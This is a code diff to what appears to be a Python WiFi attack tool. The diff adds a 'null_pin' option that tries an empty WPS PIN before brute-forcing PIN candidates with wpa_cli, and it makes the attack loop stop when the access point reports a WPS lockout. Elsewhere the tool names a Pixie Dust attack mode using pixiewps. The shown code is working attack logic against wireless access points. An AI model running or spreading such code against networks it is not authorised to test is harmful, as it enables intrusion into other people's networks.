@@ -358,6 +358,8 @@ def dry_run_command(iface, bssid, mode, options):
         if pin:
             return "wpa_cli -i {} wps_pin {} {}".format(iface, bssid, pin)
         count = len(pin_candidates(bssid, "", None, options.get("max_attempts") or 20))
+        if options.get("null_pin"):
+            return "wpa_cli -i {} wps_pin {} ''  # NULL PIN, then {} candidates".format(iface, bssid, count)
         return "wpa_cli -i {} wps_pin {} <pin>  # {} candidates".format(iface, bssid, count)
     if mode == "pixie":
         return "wpa_supplicant -K -d ... + wpa_cli wps_reg {} <pin> + pixiewps".format(bssid)
@@ -507,6 +509,8 @@ def run_attack(iface, network, mode, options=None, on_line=None, dry_run=False, 
         return result
 
     pins = pin_candidates(bssid, ssid, options.get("pin"), options.get("max_attempts") or 20)
+    if options.get("null_pin"):
+        pins = [""] + pins
     if not pins:
         return WpsResult(error="invalid WPS PIN")
     backend = ensure_backend(iface)
@@ -528,6 +532,9 @@ def run_attack(iface, network, mode, options=None, on_line=None, dry_run=False, 
             on_line("[!] {}: {}".format(pin, result.error))
         lowered = (result.error or "").lower()
         if any(word in lowered for word in ("not supported", "unsupported", "no wps", "wps is not")):
+            break
+        if any(word in lowered for word in ("locked", "lockout", "wps lock")):
+            last.error = "WPS is locked: " + (result.error or "wait for the lockout timer")
             break
         if index < len(pins):
             time.sleep(delay)
